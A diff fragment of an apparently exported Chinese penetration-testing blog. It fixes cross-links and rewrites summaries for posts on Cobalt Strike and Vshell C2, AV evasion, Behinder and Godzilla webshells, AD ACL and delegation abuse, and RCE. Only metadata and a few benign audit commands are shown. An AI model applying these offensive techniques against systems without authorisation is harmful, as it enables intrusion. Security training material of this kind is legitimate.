-延伸阅读：[文件包含：LFI 怎么读到源码，RFI 怎么变 RCE](https://www.souljian.cn/p/lfi-rfi-file-inclusion/) · [PHP 反序列化：POP 链怎么串起来](https://www.souljian.cn/p/php-unserialize-pop-chain/) · [PHP-FPM 9000 端口：未授权的两条打点与配置暴露](https://www.souljian.cn/p/php-fpm-9000-unauthorized/) · [ThinkPHP 5.x RCE](https://www.souljian.cn/p/thinkphp-5x-rce/)
+延伸阅读：[文件包含：LFI 怎么读到源码，RFI 怎么变 RCE](https://www.souljian.cn/p/lfi-rfi-file-inclusion/) · [PHP 反序列化：POP 链怎么串起来](https://www.souljian.cn/p/php-unserialize-pop-chain/) · [PHP-FPM 9000 端口：未授权的两条打点与配置暴露](https://www.souljian.cn/p/php-fpm-9000-unauthorized-rce/) · [ThinkPHP 5.x RCE](https://www.souljian.cn/p/thinkphp-5x-rce/)
 
 > 工具出处：[php_filter_chain_generator](https://github.com/synacktiv/php_filter_chain_generator)
 
@@ -5909,7 +5727,7 @@ IIS 的**详细错误页**会把物理路径、模块名、甚至 SQL 连接串�
 <httpErrors errorMode="Custom" existingResponse="Replace">
 ```
 
-延伸阅读：[Nginx 配置安全](https://www.souljian.cn/p/nginx-alias-traversal-crlf/) · [文件上传：绕过手法与不可执行的落地方式](https://www.souljian.cn/p/file-upload-bypass-webshell/) · [Windows 提权](https://www.souljian.cn/p/windows-privilege-escalation-misconfig/) · [PHP-FPM 9000 端口](https://www.souljian.cn/p/php-fpm-9000-unauthorized/)
+延伸阅读：[Nginx 配置安全](https://www.souljian.cn/p/nginx-alias-traversal-crlf/) · [文件上传：绕过手法与不可执行的落地方式](https://www.souljian.cn/p/file-upload-bypass-webshell/) · [Windows 提权](https://www.souljian.cn/p/windows-privilege-escalation-misconfig/) · [PHP-FPM 9000 端口](https://www.souljian.cn/p/php-fpm-9000-unauthorized-rce/)
 
 ## 外部核验
 
@@ -6240,7 +6058,7 @@ grep -rn "add_header.*\$arg" /etc/nginx   # 是否把参数写进头
 
 四条 grep 基本能覆盖上面四类问题的大部分实例。
 
-延伸阅读：[WAF 原理](https://www.souljian.cn/p/waf-bypass-principles/) · [IIS 常见漏洞](https://www.souljian.cn/p/iis-short-name-webdav-put/) · [Tomcat AJP](https://www.souljian.cn/p/tomcat-ajp-file-read/) · [PHP-FPM 9000 端口](https://www.souljian.cn/p/php-fpm-9000-unauthorized/)
+延伸阅读：[WAF 原理](https://www.souljian.cn/p/waf-bypass-principles/) · [IIS 常见漏洞](https://www.souljian.cn/p/iis-short-name-webdav-put/) · [Tomcat AJP](https://www.souljian.cn/p/tomcat-ajp-file-read/) · [PHP-FPM 9000 端口](https://www.souljian.cn/p/php-fpm-9000-unauthorized-rce/)
 
 <img src="/img/nginx-config-pitfalls.svg" alt="Nginx 四类配置问题的成因与正确写法">
 
@@ -6380,7 +6198,7 @@ redis-cli -h <ip> module list           # 已加载模块
 - 分类: 安全服务
 - 标签: 靶场、练习、Vulhub、DVWA
 - 发布: 2026-11-28 / 更新: 2026-11-28
-- 摘要: 常用靶场的定位、适合练什么、以及从入门到综合的四段练习路径。第一段：单点复现（2–4 周） Vulhub 挑 10 个高频漏洞：Struts2、Log4j2、Fastjson、Shiro、WebLogic、ThinkPHP、Tomcat AJP、Redis 未授权、Nacos、Confluence。
+- 摘要: 常用靶场的定位与练习顺序：从单点复现到综合渗透的四段路径，附 Vulhub 十个高频靶场。
 
 
 ## 常用靶场对照
@@ -9070,7 +8888,7 @@ adb shell settings put global http_proxy 192.168.1.20:8080
 - 分类: 域渗透
 - 标签: 域渗透、ACL、委派、权限提升
 - 发布: 2026-11-28 / 更新: 2026-11-28
-- 摘要: AD 里六类最常见的可滥用权限、对应的利用命令，以及为什么会出现在真实环境里。还有一类不是 ACL 而是委派：TrustedToAuthForDelegation（无约束委派）和 msDS-AllowedToDelegateTo（约束委派）。
+- 摘要: AD 里六类最常见的可滥用 ACL、对应利用命令，以及无约束委派与约束委派的区别。
 
 
 **只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。**
@@ -11214,7 +11032,7 @@ $ sha256sum /tmp/p.elf
 
 - URL: https://www.souljian.cn/p/cobalt-strike-plugins-evasion-detection/
 - 分类: 工具类
-- 标签: Cobalt Strike、C2、免杀、后渗透、红队
+- 标签: CobaltStrike、C2、免杀、后渗透、红队
 - 发布: 2026-08-29 / 更新: 2026-08-29
 - 摘要: 正向与反向 Listener、Staged/Stageless 生成、常用插件、免杀思路与上线后的检测点。C2 工具能把单点失陷扩大为内网批量控制，能力越强、被滥用危害越大。
 
@@ -11510,7 +11328,7 @@ CobaltStrike 的价值不在“上线”，在**上线之后能不能稳住、�
 - 分类: 工具类
 - 标签: Vshell、C2、后渗透、内网渗透、免杀
 - 发布: 2026-08-29 / 更新: 2026-08-29
-- 摘要: Vshell 深度使用：服务端部署、Agent 生成、上线控制、端口转发/Socks、横向、免杀思路与流量特征检测。Vshell 是国内轻量级 C2/后渗透平台，核心是“一台服务端管理多台主机”，功能覆盖上线、控制、隧道、横向，界面和上手比 CS 轻。
+- 摘要: Vshell 部署、Agent 生成、上线控制、端口转发与横向，附免杀思路和流量特征检测。
 
 
 <!--more-->
@@ -12545,7 +12363,7 @@ DCSync → krbtgt 的 NT/AES 密钥
 - 分类: 工具类
 - 标签: 冰蝎、哥斯拉、WebShell、加密通信、内网渗透
 - 发布: 2026-08-29 / 更新: 2026-08-30
-- 摘要: 冰蝎与哥斯拉 WebShell 管理工具完整实战：加密通信、流量伪装、功能使用、检测与防御，含架构对比图。冰蝎和哥斯拉是新一代 WebShell 管理工具，相比传统的菜刀（明文传输），核心差异是加密流量 + 伪装 Content-Type，可绕过 WAF 和流量检测。
+- 摘要: 冰蝎与哥斯拉的加密通信、流量伪装与功能对比，以及如何从流量特征上检测这类 WebShell 管理器。
 
 
 **只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。**
@@ -24550,7 +24368,7 @@ SeImpersonatePrivilege        Enabled
 - 分类: 工具类
 - 标签: Wireshark、抓包、流量分析、安全工具
 - 发布: 2026-08-29 / 更新: 2026-11-28
-- 摘要: Wireshark 用法笔记：常用显示过滤器、抓包技巧、三次握手与重传怎么判、TLS 只能看到什么，以及五个常见坑。抓包前先想过滤，别全量抓：tcpdump -i eth0 -n port 8080 -w a.pcap 抓完再拿 Wireshark 打开，比在界面里点半天快。
+- 摘要: Wireshark 用法笔记：显示过滤器、抓包技巧、三次握手与重传怎么判、TLS 能看到什么，以及五个常见坑。
 
 
 **只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。**
@@ -25573,7 +25391,7 @@ semgrep scan --config auto /src
 - 分类: 漏洞
 - 标签: RCE、代码执行、命令执行、SSTI、反序列化、Web安全
 - 发布: 2026-08-29 / 更新: 2026-11-28
-- 摘要: 两类 RCE 的区别：危险函数、SSTI、表达式注入、反序列化四个入口，回显与盲打怎么判，防御落点在哪。很多人把"命令执行"和"代码执行"当同一个词用，实际是两个不同的入口：命令执行是用户输入拼进了 shell，代码执行是用户输入拼进了解释器。
+- 摘要: 命令执行是输入拼进 shell，代码执行是拼进解释器。两类 RCE 的四个入口、回显与盲打的判别、防御落点。
 
 
 **只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。**
